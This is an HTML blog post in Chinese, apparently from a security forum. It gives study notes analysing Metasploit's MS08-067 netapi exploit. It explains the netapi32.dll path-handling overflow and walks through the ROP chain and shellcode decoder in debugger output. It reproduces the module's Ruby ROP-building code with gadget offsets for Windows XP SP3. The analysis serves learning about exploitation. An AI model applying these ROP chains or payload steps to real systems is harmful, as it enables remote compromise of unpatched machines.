@@ -1,0 +1,375 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>深入理解ms08_067_netapi.rb</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>深入理解ms08_067_netapi.rb</h1>
+
+<div class="meta">
+
+作者：panda
+
+<br>
+
+发布时间：2012-12-26 16:07:28
+
+<br>
+
+浏览：6154
+
+&nbsp;&nbsp;
+
+评论：17
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">深入理解ms08_067_netapi.rb</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-12-26 16:07:28</span>
+<span class="meta_comments"><a href="articles-21384.html#comments">17</a></span>
+                        <span class="meta_author"><a href="members-profile-5694.html" title="panda" rel="author" class="article-meta-data"><i class="fa fa-user"></i>panda</a></span>
+                        <span class="meta_eyes">6154</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">研究了一下BT5中的ms08_067_netapi.rb,有点收获写出来希望兄弟们喜欢<br>
+<br>
+高手们觉得深度不够或已经过时，莫要见笑，晚辈水平有限，谢谢！<br>
+<br>
+我把原模块精简了一下，就针对两个目标Windows XP SP3 Chinese - Simplified (NX)和Windows XPSP3 English (AlwaysOn NX)'。<br>
+<br>
+前者主要是利用了acgenral.dll中的如下代码，来'DisableNX' ，进而执行堆栈中的shellcode；而后者较为复杂一点，<br>
+<br>
+主要是利用ROP（Return Oriented Programming）创建一个具有可执行权限的堆，再将shellcode拷贝进去执行。<br>
+<br>
+不是科普文章，只能算一篇学习笔记。<br>
+<br>
+58fc17c2 6a04&nbsp; &nbsp;&nbsp; &nbsp;push 4<br>
+<br>
+58fc17c4 8d4508&nbsp;&nbsp;lea&nbsp;&nbsp;eax,[ebp+8]<br>
+<br>
+58fc17c7 50&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; push eax<br>
+<br>
+58fc17c8 6a22&nbsp; &nbsp;&nbsp; &nbsp;push 22h<br>
+<br>
+58fc17ca 6aff&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;push&nbsp;&nbsp;0FFFFFFFFh<br>
+<br>
+58fc17cc c7450802000000&nbsp; &nbsp;mov&nbsp;&nbsp;dword ptr [ebp+8],2<br>
+<br>
+58fc17d3 ff150414fb58&nbsp;&nbsp;call&nbsp;&nbsp;ntdll!ZwSetInformationProcess (7c92dc80)<br>
+<br>
+<br>
+<br>
+溢出原因：<br>
+<br>
+Svchost.exe进程中的netapi32.dll中<br>
+&nbsp; &nbsp;&nbsp;&nbsp;5B86A5A1&nbsp; &nbsp; 50&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;push eax<br>
+&nbsp; &nbsp;&nbsp;&nbsp;5B86A5A2&nbsp; &nbsp; 57&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;push edi<br>
+&nbsp; &nbsp;&nbsp;&nbsp;5B86A5A3&nbsp; &nbsp; FF15 7012865B&nbsp; &nbsp;&nbsp; &nbsp;call dword ptr ds:[&lt;&amp;msvcrt.wcscpy&gt;]&nbsp;&nbsp;<br>
+<br>
+// 例如：要处理的参数path为\aaaa\..\..\bbbbbbb<br>
+<br>
+把它放在缓冲区内形如：\aaaa\..\..\bbbbbbb<br>
+<br>
+而堆栈中数据形式为：\ cccccccccccc\aaaa\..\..\bbbbbbb，也就是在缓冲区前面不远处有一个字符’ \’;<br>
+<br>
+我们目的是要将path中的 ‘\..’和’ \.’去除，把路径加以简化。但是下面的代码导致了数据拷贝时出现了越界，堆栈被破坏从而发生了溢出。<br>
+<br>
+5B878AD3 mov esi,edi<br>
+<br>
+5B878AD5 lea eax,dword ptr ds:[edi-2] //越界到了拷贝缓冲区的首地址之前，并继续拷贝<br>
+<br>
+5B878AD8&nbsp;&nbsp;jmp short netapi32.5B878AE1<br>
+<br>
+5B878ADA&nbsp;&nbsp;cmp eax,dword ptr ss:[ebp+8]<br>
+<br>
+5B878ADD&nbsp;&nbsp;je short netapi32.5B878AE7<br>
+<br>
+5B878ADF&nbsp;&nbsp;dec eax<br>
+<br>
+5B878AE0&nbsp;&nbsp;dec eax<br>
+<br>
+5B878AE1&nbsp;&nbsp;cmp word ptr ds:[eax],5C<br>
+<br>
+5B878AE5&nbsp;&nbsp;jnz short netapi32.5B878ADA //找到原缓冲区前面的某个'\'停下，下次数据拷贝到该处<br>
+<br>
+<br>
+<br>
+//注意在原缓冲区前面的那个'\'是在调用完下面这句后留在堆栈中的废弃数据，程序错误地认为是path中的字符，结果被恶意利用。<br>
+<br>
+5B86A237 call dword ptr ds:[&lt;&amp;ntdll.RtlIsDosDeviceName_U&gt;]<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+英文版溢出前截图<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+<br>
+<br>
+英文版溢出后截图<br>
+<br>
+调试技巧：<br>
+1、如何找到Svchost.exe进程(通常有好几个Svchost.exe进程)你可以先溢出，而后执行下面的命令，获悉进程pid；<br>
+meterpreter &gt; getpid<br>
+Current pid: 1036<br>
+2、或者你在任务管理器中找到占用内存最多的那个Svchost.exe进程<br>
+3、开启两个虚拟机，一个运行BT5，另一个运行XP SP3英文版,先用调试器附加找的Svchost.exe进程，<br>
+在5B86A40B 处下断；而后用BT5进行溢出，即可断下。 <br>
+<br>
+<br>
+英文版调试笔记：<br>
+模块中rop的生成函数<br>
+def generate_rop(version)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; free_byte = "\x90"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; gadget1 = free_byte + "\x5a\x59\xc3"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; gadget2 = free_byte + "\x89\xc7" + "\x83\xc7\x0c" + "\x6a\x7f" + "\x59" + "\xf2\xa5" + free_byte<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; dws = gadget2.unpack('V*')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; gadget3 = "\xcc" + free_byte + "\xeb\x5a"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; module_name = 'ACGENRAL.DLL'<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; # module_base for XP SP3 English version<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; module_base = 0x6f880000&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; rvasets = {}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; rvasets['5.1.2600.5512'] = {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'call_HeapCreate'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;=&gt; 0x21286,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'add eax, ebp / mov ecx, 0x59ffffa8 / ret' =&gt; 0x2e796,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'pop ecx / ret'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; =&gt; 0x2e796+6,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'mov [eax], ecx / ret'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;=&gt; 0xd296,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'jmp eax'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; =&gt; 0x19c6f,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'mov [eax+8], edx / mov [eax+0xc], ecx / mov [eax+0x10], ecx / ret' =&gt; 0x10a56,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'mov [eax+0x10], ecx / ret'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; =&gt; 0x10a56 + 6,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'add eax, 8 / ret'&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; =&gt; 0x29c64<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;}<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; rop = [&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;0x00018000,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'call_HeapCreate',# get some RWX memory via HeapCreate<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;0x01040110, # HeapCreate 3 parameters<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;0x01010101,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;0x01010101,&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'add eax, ebp / mov ecx, 0x59ffffa8 / ret',&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'pop ecx / ret',<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;gadget1.unpack('V').first,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'mov [eax], ecx / ret',<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'jmp eax',<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;dws[0],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;dws[1],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'mov [eax+8], edx / mov [eax+0xc], ecx / mov [eax+0x10], ecx / ret',&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'pop ecx / ret',<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;dws[2],<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'mov [eax+0x10], ecx / ret',<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'add eax, 8 / ret',<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;'jmp eax',&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;gadget3.unpack('V').first<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ]<br>
+…….<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ret = rop.pack('V*')<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;end <br>
+<br>
+<br>
+英文版溢出后执行rop流程：<br>
+1、<br>
+6F8A1286 FF15 E411886F&nbsp;&nbsp;call dword ptr ds:[&lt;&amp;KERNEL32.HeapCreate&gt;] //kernel32.HeapCreate<br>
+6F8A128C&nbsp; &nbsp; A3 2C808B6F&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;mov dword ptr ds:[6F8B802C],eax<br>
+6F8A1291&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+0351F45C&nbsp; &nbsp;01040110&nbsp;&nbsp;|Flags = HEAP_REALLOC_IN_PLACE_ONLY|1040100<br>
+0351F460&nbsp; &nbsp;01010101&nbsp;&nbsp;|InitialSize = 1010101 (16843009.)<br>
+0351F464&nbsp; &nbsp;01010101&nbsp;&nbsp;\MaximumSize = 1010101 (16843009.)<br>
+2、<br>
+//eax是新开的堆起始地址 ebp=00018000，执行后eax=03788000<br>
+6F8AE796&nbsp; &nbsp; 01E8&nbsp;&nbsp;add eax,ebp&nbsp; &nbsp;<br>
+6F8AE798&nbsp; &nbsp; B9 A8FFFF59&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;mov ecx,59FFFFA8<br>
+6F8AE79D&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+3、<br>
+6F8AE79C&nbsp; &nbsp; 59&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pop ecx&nbsp;&nbsp;//弹出栈顶数据0xC3595A90给ecx<br>
+6F8AE79D&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+4、<br>
+6F88D296&nbsp; &nbsp; 8908&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;mov dword ptr ds:[eax],ecx //再放入前面开辟的堆中<br>
+6F88D298&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+5、<br>
+6F899C6F&nbsp;&nbsp;- FFE0&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;jmp eax&nbsp;&nbsp;// jmp 03788000，跳到堆中去执行刚才放入堆中的指令<br>
+6、<br>
+03788000&nbsp; &nbsp; 90&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;nop&nbsp; &nbsp;&nbsp;&nbsp;//就是这几条了<br>
+03788001&nbsp; &nbsp; 5A&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pop edx&nbsp;&nbsp;//edx赋值0x83C78990<br>
+03788002&nbsp; &nbsp; 59&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pop ecx&nbsp;&nbsp;//ecx赋值0x7F6A0CC7<br>
+03788003&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+7、<br>
+6F890A56&nbsp; &nbsp; 8950 08&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;mov dword ptr ds:[eax+8],edx //继续放到堆中 <br>
+6F890A59&nbsp; &nbsp; 8948 0C&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;mov dword ptr ds:[eax+C],ecx<br>
+6F890A5C&nbsp; &nbsp; 8948 10&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;mov dword ptr ds:[eax+10],ecx<br>
+6F890A5F&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+8、<br>
+6F8AE79C&nbsp; &nbsp; 59&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pop ecx&nbsp;&nbsp;//ecx赋值90A5F259<br>
+6F8AE79D&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+9、<br>
+6F890A5C&nbsp; &nbsp; 8948 10&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;mov dword ptr ds:[eax+10],ecx&nbsp;&nbsp;//继续放到堆中<br>
+6F890A5F&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+10、<br>
+6F8A9C64&nbsp; &nbsp; 83C0 08&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;add eax,8 //执行后eax=0x03788008<br>
+6F8A9C67&nbsp; &nbsp; C3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;retn<br>
+11、<br>
+6F899C6F&nbsp;&nbsp;- FFE0&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;jmp eax&nbsp;&nbsp;// 跳到堆中0x03788008处去执行刚才放入的指令<br>
+12、<br>
+03788008&nbsp; &nbsp; 90&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;nop<br>
+03788009&nbsp; &nbsp; 89C7&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;mov edi,eax<br>
+0378800B&nbsp; &nbsp; 83C7 0C&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;add edi,0C //执行后edi=0x03788014<br>
+0378800E&nbsp; &nbsp; 6A 7F&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;push 7F<br>
+03788010&nbsp; &nbsp; 59&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pop ecx&nbsp;&nbsp;//移动0x7f个dword<br>
+03788011&nbsp; &nbsp; F2:A5&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;repne movs dword ptr es:[edi],dword ptr ds:[esi] //将栈中的shellcode等数据转到堆中<br>
+03788013&nbsp; &nbsp; 90&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;nop<br>
+03788014&nbsp; &nbsp; 0000&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;add byte ptr ds:[eax],al<br>
+03788016&nbsp; &nbsp; 0000&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;add byte ptr ds:[eax],al<br>
+.....<br>
+13、<br>
+执行完上面的repne movs，下步要执行的指令就准备好了<br>
+03788013&nbsp; &nbsp; 90&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;nop<br>
+03788014&nbsp; &nbsp; 8A6F 7F&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;mov ch,byte ptr ds:[edi+7F]<br>
+03788017&nbsp; &nbsp; 0000&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;add byte ptr ds:[eax],al<br>
+03788019&nbsp; &nbsp; 00CC&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;add ah,cl<br>
+0378801B&nbsp; &nbsp; 90&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;nop<br>
+0378801C&nbsp; &nbsp; EB 5A&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;jmp short 03788078&nbsp;&nbsp;//rop最后2字节是个短跳转，跳到编码后的payload处执行<br>
+0378801E&nbsp; &nbsp; 4E&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;dec esi&nbsp;&nbsp;//下面是2字节随机生成的 Rex::Text.rand_text_alpha(2)<br>
+0378801F&nbsp; &nbsp; 61&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;popad<br>
+03788020&nbsp; &nbsp; 0000&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;add byte ptr ds:[eax],al // NULL termination<br>
+14、<br>
+//payload开始执行，不远处就是解码shellcode<br>
+03788078&nbsp; &nbsp; 25 49B067B3&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;and eax,B367B049&nbsp;&nbsp;<br>
+0378807D&nbsp; &nbsp; 2D E2276692&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;sub eax,926627E2<br>
+03788082&nbsp; &nbsp; 75 15&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;jnz short 03788099<br>
+03788084&nbsp; &nbsp; BA 057A1D3D&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;mov edx,3D1D7A05<br>
+.......<br>
+037880C2&nbsp; &nbsp; 6A 4C&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;push 4C<br>
+037880C4&nbsp; &nbsp; 59&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pop ecx<br>
+037880C5&nbsp; &nbsp; D9EE&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;fldz&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+037880C7&nbsp; &nbsp; D97424 F4&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; fstenv (28-byte) ptr ss:[esp-C] //把前一条指令的虚拟地址压栈<br>
+037880CB&nbsp; &nbsp; 5B&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;pop ebx&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; //ebx=0x037880C5<br>
+037880CC&nbsp; &nbsp; 8173 13 E4F6986B&nbsp; &nbsp;xor dword ptr ds:[ebx+13],6B98F6E4&nbsp; &nbsp;//偏移0x13<br>
+037880D3&nbsp; &nbsp; 83EB FC&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;sub ebx,-4<br>
+037880D6&nbsp;&nbsp;^ E2 F4&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;loopd short 037880CC //循环解码相对与fldz指令偏移0x13处开始的数据<br>
+037880D8&nbsp; &nbsp; 65:32CC&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;xor cl,ah&nbsp;&nbsp;//此处开始为待解码的shellcode<br>
